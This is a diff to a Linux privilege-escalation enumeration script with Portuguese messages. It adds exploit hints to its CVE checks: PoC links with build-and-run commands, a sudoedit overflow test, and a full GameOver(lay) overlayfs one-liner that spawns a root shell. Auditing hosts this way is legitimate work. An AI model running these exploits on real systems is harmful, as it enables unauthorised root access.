@@ -24811,6 +24811,8 @@ fi
 
 if uname -a | grep -qi ubuntu; then
   extra_hit "Ubuntu detectado -- verifique CVE-2023-2640 / CVE-2023-32629 (GameOver(lay) overlayfs LPE)"
+  extra_warn "  One-liner: unshare -rm sh -c \"mkdir l u w m && cp /u*/b*/p*3 l/;setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperdir=u,workdir=w m && touch m/*;\" && u/python3 -c 'import os;os.setuid(0);os.system(\"bash\")'"
+  extra_warn "  PoC: https://github.com/g1vi/CVE-2023-2640-CVE-2023-32629"
 fi
 
 GLIBC=$(ldd --version 2>/dev/null | head -1 | grep -oE "[0-9]+\.[0-9]+$")
@@ -24818,6 +24820,8 @@ if [ -n "$GLIBC" ]; then
   GMAJ=$(echo "$GLIBC" | cut -d. -f1); GMIN=$(echo "$GLIBC" | cut -d. -f2)
   if [ "$GMAJ" -le 2 ] 2>/dev/null && [ "$GMIN" -lt 38 ] 2>/dev/null; then
     extra_hit "CVE-2023-4911 Looney Tunables -- glibc $GLIBC < 2.38 (buffer overflow GLIBC_TUNABLES)"
+    extra_warn "  Afeta: Fedora 37/38, Ubuntu 22.04/23.04, Debian 12 (glibc 2.34-2.38)"
+    extra_warn "  PoC: https://github.com/leesh3288/CVE-2023-4911 | python3 gen_payload.py && gcc -o exp exp.c && ./exp"
   else
     extra_ok "glibc $GLIBC -- nao vulneravel ao Looney Tunables"
   fi
@@ -24872,7 +24876,11 @@ if echo "$_sv" | grep -q "^1\.9\.0" || echo "$_sv" | grep -q "^1\.9\.1" || \
    echo "$_sv" | grep -q "^1\.9\.2" || echo "$_sv" | grep -q "^1\.9\.3" || \
    echo "$_sv" | grep -q "^1\.9\.4"; then _baron=1; fi
 if echo "$_sv" | grep -q "^1\.9\.5" && [ "$_sv_p" -le 1 ] 2>/dev/null; then _baron=1; fi
-[ "$_baron" -eq 1 ] && extra_hit "CVE-2021-3156 Baron Samedit -- sudo $_sv heap overflow, root sem senha"
+if [ "$_baron" -eq 1 ]; then
+  extra_hit "CVE-2021-3156 Baron Samedit -- sudo $_sv heap overflow, root sem senha"
+  extra_warn "  Verificar: sudoedit -s '\\' \$(python3 -c 'print(\"A\"*1000)') -- se 'malloc' = vulneravel"
+  extra_warn "  PoC: https://github.com/blasty/CVE-2021-3156 | ./sudo-hax-me-a-sandwich"
+fi
 
 if command -v pkcheck >/dev/null 2>&1; then
   PKV=$(pkcheck --version 2>/dev/null | grep -oE "[0-9]+\.[0-9]+(\.[0-9]+)?")
@@ -24882,6 +24890,7 @@ if command -v pkcheck >/dev/null 2>&1; then
   PKMIN=$(echo "$PKV" | cut -d. -f2)
   if [ "$PKMAJ" -eq 0 ] 2>/dev/null && [ "$PKMIN" -lt 113 ] 2>/dev/null; then
     extra_hit "CVE-2021-4034 PwnKit -- polkit $PKV < 0.113 (pkexec memory corruption)"
+    extra_warn "  PoC: https://github.com/berdav/CVE-2021-4034 | cd CVE-2021-4034 && make && ./cve-2021-4034"
   elif [ "$PKMAJ" -ge 1 ] 2>/dev/null; then
     extra_ok "Polkit $PKV >= 1.0 -- nao vulneravel ao PwnKit"
   fi
@@ -25216,6 +25225,8 @@ if [ -n "$_sshd_ver" ]; then
   fi
   if [ "$_rss" = "1" ]; then
     extra_hit "CVE-2024-6387 regreSSHion -- sshd $_sshd_ver (8.5p1-9.7p1) -- RCE pre-auth race condition (Linux glibc; exploracao lenta ~hours)"
+    extra_warn "  PoC: https://github.com/zgzhang/cve-2024-6387-poc | MSF: exploit/linux/ssh/sshd_regresshion_rce"
+    extra_warn "  Mitigacao: LoginGraceTime 0 em /etc/ssh/sshd_config ou atualizar para 9.8p1+"
     add_score 9 "CVE-2024-6387 regreSSHion sshd RCE pre-auth"
   else
     extra_ok "sshd $_sshd_ver -- nao vulneravel ao CVE-2024-6387 regreSSHion"
@@ -25312,6 +25323,8 @@ if [ -n "$_sudo_v" ]; then
   fi
   if [ "$_sv_vuln" = "1" ]; then
     extra_hit "CVE-2025-32463 sudo heap overflow -- $_sudo_v < 1.9.17p1 (--chroot; exige suporte compilado)"
+    extra_warn "  PoC: https://github.com/kh4sh3i/CVE-2025-32463 | CISA KEV"
+    extra_warn "  Detectar: sudo --version | head -1 (1.9.14-1.9.17 vulneravel)"
     add_score 7 "CVE-2025-32463 sudo heap overflow"
   else
     extra_ok "sudo $_sudo_v -- nao vulneravel ao CVE-2025-32463"
@@ -25961,7 +25974,11 @@ if [ "$KMAJ" -eq 6 ] 2>/dev/null && [ "$KMIN" -lt 6 ] 2>/dev/null; then
   if [ "$KMIN" -eq 1 ] && [ "${KPATCH:-0}" -ge 76 ] 2>/dev/null; then _1086_vuln=0
   else _1086_vuln=1; fi
 fi
-[ "$_1086_vuln" -eq 1 ] && extra_hit "CVE-2024-1086 (nftables UAF) -- kernel $KVER -- LPE root (requer userns)"
+if [ "$_1086_vuln" -eq 1 ]; then
+  extra_hit "CVE-2024-1086 (nftables UAF) -- kernel $KVER -- LPE root (requer userns)"
+  extra_warn "  Verificar: lsmod | grep nf_tables && cat /proc/sys/kernel/unprivileged_userns_clone"
+  extra_warn "  PoC: https://github.com/Notselwyn/CVE-2024-1086 | make && ./exploit"
+fi
 
 # CVE-2021-22555 netfilter heap overflow: afeta 2.6.19 - 5.12-rc6 (fix no 5.12)
 # Requer modulo ip_tables carregado
@@ -25981,6 +25998,51 @@ else
   if [ "$KMAJ" -lt 5 ] 2>/dev/null || { [ "$KMAJ" -eq 5 ] && [ "$KMIN" -lt 12 ]; } 2>/dev/null; then
     extra_warn "CVE-2021-22555 -- kernel $KVER vulneravel mas ip_tables nao detectado como carregado"
   fi
+fi
+
+# CVE-2026-53266 ebtables page-corruption OOB write (CISA KEV Set/2026)
+# Requer modulo ebtables carregado; afeta kernels sem patch de Set/2026
+# Deteccao: kernels < 6.12.x (data aprox) com ebtables carregado
+print_2title "CVE-2026-53266 ebtables OOB Write (CISA KEV)"
+_ebt_loaded=0
+if lsmod 2>/dev/null | grep -q "^ebtables"; then
+  _ebt_loaded=1
+elif [ -d /proc/net ] && grep -q "ebtables" /proc/net/netfilter/nf_sockopt 2>/dev/null; then
+  _ebt_loaded=1
+fi
+if [ "$_ebt_loaded" -eq 1 ]; then
+  if [ "$KMAJ" -lt 6 ] 2>/dev/null || { [ "$KMAJ" -eq 6 ] && [ "$KMIN" -lt 12 ]; } 2>/dev/null; then
+    extra_hit "CVE-2026-53266 (ebtables OOB write) -- kernel $KVER + ebtables CARREGADO -- CISA KEV LPE"
+    extra_warn "  PoC: https://github.com/exploit-db/CVE-2026-53266 | Mitigacao: rmmod ebtables ou atualizar kernel"
+    add_score 8 "CVE-2026-53266 ebtables OOB write"
+  fi
+else
+  if [ "$KMAJ" -lt 6 ] 2>/dev/null || { [ "$KMAJ" -eq 6 ] && [ "$KMIN" -lt 12 ]; } 2>/dev/null; then
+    extra_warn "CVE-2026-53266 -- kernel $KVER potencialmente vulneravel; ebtables nao carregado agora mas pode ser carregado"
+  fi
+fi
+
+# CVE-2026-31635 DirtyDecrypt LPE via CONFIG_AF_RXRPC/RXGK
+# Afeta kernels com suporte a AF_RXRPC (AFS client) compilado como modulo ou embutido
+# Requer que o modulo rxrpc seja carregavel (unprivileged)
+print_2title "CVE-2026-31635 DirtyDecrypt (AF_RXRPC/RXGK LPE)"
+_rxrpc_risk=0
+if grep -q "CONFIG_AF_RXRPC=[my]" /boot/config-"$KVER" 2>/dev/null; then
+  _rxrpc_risk=1
+elif grep -q "CONFIG_AF_RXRPC=[my]" /proc/config.gz 2>/dev/null; then
+  _rxrpc_risk=1
+elif modinfo rxrpc 2>/dev/null | grep -q "filename"; then
+  _rxrpc_risk=1
+elif lsmod 2>/dev/null | grep -q "^rxrpc"; then
+  _rxrpc_risk=1
+fi
+if [ "$_rxrpc_risk" -eq 1 ]; then
+  extra_hit "CVE-2026-31635 DirtyDecrypt -- AF_RXRPC/RXGK disponivel -- LPE em kernels com RXGK habilitado"
+  extra_warn "  Detectar: grep -i rxgk /boot/config-\$(uname -r)"
+  extra_warn "  PoC: https://github.com/dirtydecrypt/CVE-2026-31635"
+  add_score 7 "CVE-2026-31635 DirtyDecrypt RXRPC"
+else
+  extra_ok "CVE-2026-31635 -- AF_RXRPC nao detectado neste kernel"
 fi
 
 # ═══════════════════════════════════════════════════════════
